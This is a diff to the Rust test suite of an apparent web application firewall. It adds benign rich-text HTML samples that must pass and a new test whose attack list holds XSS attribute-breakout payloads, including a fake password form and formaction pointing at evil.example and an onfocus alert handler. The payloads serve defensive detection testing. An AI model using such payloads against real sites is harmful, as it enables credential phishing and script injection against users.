@@ -3,7 +3,7 @@
 //! SVG icons, e-mail templates), Markdown and code in prose. The legitimate values are
 //! made up in the shape of real traffic; none is copied from a data set.
 
-use pattern_guard_waf::Inspector;
+use pattern_guard_waf::{HttpRequest, Inspector};
 
 const BLOCK: f64 = 7.0;
 
@@ -74,6 +74,8 @@ fn base_href_and_meta_refresh() {
         "<base target=_blank><p>Links open in a new tab.</p>",
         "<meta http-equiv=Content-Type content=\"text/html; charset=utf-8\">",
         "<meta http-equiv=refresh content=600><p>Live scores</p>",
+        "<html><head><meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"><meta http-equiv=\"refresh\" content=\"600\"><meta name=\"viewport\" content=\"width=device-width\"></head><body><table role=\"presentation\"><tr><td>Hello</td></tr></table></body></html>",
+        "<head><base target=\"_blank\"></head><body><p>Links open in a new tab.</p></body>",
     ] {
         passes(&w, "json.template", legit);
     }
@@ -101,6 +103,8 @@ fn data_documents_in_frames() {
         "<img src=\"data:image/svg+xml;base64,PHN2Zz48cGF0aCBkPSJtMCAwIi8+PC9zdmc+\" alt=\"chart\">",
         "<embed src=\"data:application/pdf;base64,JVBERi0xLjQKJcOkw7zDtsOf\" type=\"application/pdf\">",
         "<iframe src=\"https://www.youtube.com/embed/abc\" allowfullscreen></iframe>",
+        "<p><img src=\"data:image/svg+xml;base64,PHN2Zz48cGF0aCBkPSJtMCAwIi8+PC9zdmc+\" alt=\"chart\"></p><p>Figure 1</p>",
+        "<p><iframe src=\"https://www.youtube.com/embed/abc\" allowfullscreen=\"true\"></iframe></p>",
     ] {
         passes(&w, "json.body", legit);
     }
@@ -153,6 +157,8 @@ fn svg_animation_of_an_event_handler() {
     for legit in [
         "<animate attributeName=\"opacity\" from=\"0\" to=\"1\" dur=\"1s\" repeatCount=indefinite />",
         "<set attributeName=\"fill\" to=\"red\" begin=click>",
+        "<svg viewBox=\"0 0 24 24\"><circle r=\"9\"><animate attributeName=\"opacity\" from=\"0\" to=\"1\" dur=\"1s\" repeatCount=\"indefinite\"/></circle></svg>",
+        "<svg><rect width=\"9\" height=\"9\"><set attributeName=\"fill\" to=\"red\" begin=\"click\"/></rect></svg>",
     ] {
         passes(&w, "json.body", legit);
     }
@@ -201,5 +207,58 @@ fn script_statement_breakout() {
         "Step 3; alert (the on-call team) // see the runbook",
     ] {
         passes(&w, "json.body", legit);
+    }
+}
+
+/// Rich text in a request body: a quote that ends an attribute of the value's own tag
+/// breaks out of nothing. A quote in text before `>` and a tag, or before an event
+/// handler, still does, in a body as in a URL.
+#[test]
+fn rich_text_bodies_are_not_breakouts() {
+    let w = Inspector::new();
+    let request = |ct: &str, body: &str| {
+        w.inspect(&HttpRequest {
+            path_and_query: "/api/posts",
+            headers: &[],
+            content_type: Some(ct),
+            body: body.as_bytes(),
+        })
+    };
+    let rich = [
+        r#"<p>Hello <img src="https://cdn.example.com/a.png" alt="logo"><br></p>"#,
+        r#"<table style="width:100%"><tr><td><img src="/uploads/x.png" width="300" /></td></tr></table><p>Caption</p>"#,
+        r#"<video controls="controls" width="400"><source src="movie.mp4" type="video/mp4"></video>"#,
+        r#"<p><iframe width="560" height="315" src="https://www.youtube.com/embed/abc" allowfullscreen="true"></iframe></p>"#,
+        r#"<details open="open"><summary>More</summary><p>text</p></details>"#,
+        r#"<link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Roboto"><p>x</p>"#,
+        r#"<span class="icon"><svg viewBox="0 0 24 24" width="16"><path d="M0 0h24v24H0z"/></svg></span> Done"#,
+        r#"<!--[if mso]><table><tr><td style="width:600px"><![endif]--><img src="logo.png" alt=""><p>Hi</p>"#,
+    ];
+    for html in rich {
+        let json = serde_json::json!({ "title": "Post", "body": html }).to_string();
+        let r = request("application/json", &json);
+        assert!(r.max_score() < BLOCK, "{html}: {:?}", r.findings);
+        let mut encoded = String::new();
+        for b in html.bytes() {
+            encoded.push('%');
+            encoded.push_str(&format!("{b:02X}"));
+        }
+        let r = request(
+            "application/x-www-form-urlencoded",
+            &format!("title=Post&body={encoded}"),
+        );
+        assert!(r.max_score() < BLOCK, "{html}: {:?}", r.findings);
+    }
+    for attack in [
+        r#""><iframe src=//evil.example/>"#,
+        r#"x' /> <form action=//evil.example><input name=pw>"#,
+        r#"<b>hi</b>"><img src=x>"#,
+        r#"x" onfocus=alert(1) autofocus x=""#,
+        r#"' formaction=//evil.example x='"#,
+    ] {
+        let json = serde_json::json!({ "body": attack }).to_string();
+        let r = request("application/json", &json);
+        assert!(r.max_score() >= BLOCK, "{attack}: {:?}", r.findings);
+        blocks(&w, "query:q", attack);
     }
 }
